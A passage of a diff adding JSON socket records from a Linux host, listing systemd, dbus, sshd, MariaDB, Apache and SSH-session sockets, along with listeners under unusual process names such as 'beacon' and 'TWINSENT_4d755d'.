+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "/run/udev/control:1568",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "-:2449",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "-:2450",
+      "remote": "-:2451",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "local": "-:2451",
+      "remote": "-:2450",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5215",
+      "remote": "/run/systemd/journal/stdout:5216",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5215",
+      "remote": "/run/systemd/journal/stdout:5216",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "groups:0x800405dd:1",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_ROUTE",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5236",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:682",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_GENERIC",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "/run/systemd/netif/io.systemd.Network:5243",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "groups:0x00000002:682",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5247",
+      "remote": "-:5248",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5248",
+      "remote": "-:5247",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5249",
+      "remote": "-:5250",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:5250",
+      "remote": "-:5249",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "ens6:-",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "0x88cc",
+      "family": "AF_PACKET"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": ":::58",
+      "remote": ":::0",
+      "state": "UNCONNECTED",
+      "proto": "ICMPv6",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "10.64.0.4:68",
+      "remote": "0.0.0.0:0",
+      "state": "UNCONNECTED",
+      "proto": "UDP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": "-:682",
+      "remote": "group:0x00000000,lkm:nfnetlink:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_NETFILTER",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "local": ":5414",
+      "remote": "/run/dbus/system_bus_socket:6245",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:6226",
+      "remote": "/run/systemd/journal/stdout:5437",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:6226",
+      "remote": "/run/systemd/journal/stdout:5437",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6194",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:0",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_AUDIT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:6241",
+      "remote": "-:6242",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:6242",
+      "remote": "-:6241",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6244",
+      "remote": ":5412",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6245",
+      "remote": ":5414",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6246",
+      "remote": ":5415",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6321",
+      "remote": ":6320",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:5631",
+      "remote": ":5620",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:5701",
+      "remote": "-:5700",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "/run/dbus/system_bus_socket:6684",
+      "remote": ":5880",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "local": "-:6748",
+      "remote": "/run/systemd/journal/dev-log:1564",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "-:6280",
+      "remote": "/run/systemd/journal/stdout:5498",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "-:6280",
+      "remote": "/run/systemd/journal/stdout:5498",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "-:5605",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "groups:0x00000002:749",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "groups:0x00000002:2197027947",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "groups:0x00000002:3123245674",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": "groups:0x00000002:3313184114",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "local": ":5620",
+      "remote": "/run/dbus/system_bus_socket:5631",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "local": "-:5676",
+      "remote": "/run/systemd/journal/stdout:5677",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "local": "-:5676",
+      "remote": "/run/systemd/journal/stdout:5677",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "local": "-:5700",
+      "remote": "/run/dbus/system_bus_socket:5701",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd",
+      "local": "-:6467",
+      "remote": "/run/systemd/journal/stdout:5684",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd",
+      "local": "-:6467",
+      "remote": "/run/systemd/journal/stdout:5684",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd",
+      "local": "0.0.0.0:22",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd",
+      "local": ":::22",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:6660",
+      "remote": "/run/systemd/journal/stdout:5827",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:6660",
+      "remote": "/run/systemd/journal/stdout:5827",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5847",
+      "remote": "/run/systemd/journal/socket:1565",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "/run/user/1000/openssh_agent:5889",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "groups:0x00000002:831",
+      "remote": "group:0x00000000:0",
+      "state": "UNCONNECTED",
+      "proto": "NETLINK_KOBJECT_UEVENT",
+      "family": "AF_NETLINK"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "/run/user/1000/systemd/notify:5872",
+      "remote": "-:-",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5873",
+      "remote": "-:5874",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5874",
+      "remote": "-:5873",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5875",
+      "remote": "-:5876",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5876",
+      "remote": "-:5875",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5877",
+      "remote": "-:5878",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "-:5878",
+      "remote": "-:5877",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": "/run/user/1000/systemd/private:5879",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "local": ":5880",
+      "remote": "/run/dbus/system_bus_socket:6684",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "local": "-:6660",
+      "remote": "/run/systemd/journal/stdout:5827",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "local": "-:6660",
+      "remote": "/run/systemd/journal/stdout:5827",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "local": "-:6669",
+      "remote": "/run/systemd/journal/dev-log:1564",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "local": "-:1542",
+      "remote": "-:1541",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "local": "-:1544",
+      "remote": "-:1543",
+      "state": "CONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "statement_timer",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "statement_timer",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "statement_timer",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "statement_timer",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "checkpoint_bg",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "checkpoint_bg",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "checkpoint_bg",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "checkpoint_bg",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "io_uring_wait",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "io_uring_wait",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "io_uring_wait",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "io_uring_wait",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "ib_tpool_worker",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "ib_tpool_worker",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "ib_tpool_worker",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "ib_tpool_worker",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "page_cleaner",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "page_cleaner",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "page_cleaner",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "page_cleaner",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "manager",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "manager",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "manager",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "manager",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "signal_handler",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "signal_handler",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "signal_handler",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "signal_handler",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "-:20568",
+      "remote": "/run/systemd/journal/stdout:20570",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "127.0.0.1:3306",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 11021,
+      "comm": "one_connection",
+      "local": "/run/mysqld/mysqld.sock:19576",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "local": "0.0.0.0:0",
+      "remote": "0.0.0.0:0",
+      "state": "CLOSE",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "local": ":::8080",
+      "remote": ":::0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET6"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "local": "/tmp/tmux-0/default:25164",
+      "remote": "-:-",
+      "state": "LISTEN",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "local": "-:25365",
+      "remote": "/run/systemd/journal/stdout:25750",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "local": "-:25365",
+      "remote": "/run/systemd/journal/stdout:25750",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "local": "0.0.0.0:22193",
+      "remote": "0.0.0.0:0",
+      "state": "LISTEN",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session",
+      "local": "-:108789",
+      "remote": "/run/systemd/journal/dev-log:1564",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session",
+      "local": "10.64.0.4:22",
+      "remote": "10.255.255.249:55194",
+      "state": "ESTABLISHED",
+      "proto": "TCP",
+      "family": "AF_INET"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session",
+      "local": "-:108769",
+      "remote": "-:0",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session",
+      "local": "-:109814",
+      "remote": "-:109813",
+      "state": "ESTABLISHED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
+      "pid": 24117,
+      "comm": "sshd-session",
+      "local": "-:108789",
+      "remote": "/run/systemd/journal/dev-log:1564",
+      "state": "UNCONNECTED",
+      "proto": "-",
+      "family": "AF_UNIX"
+    },
+    {
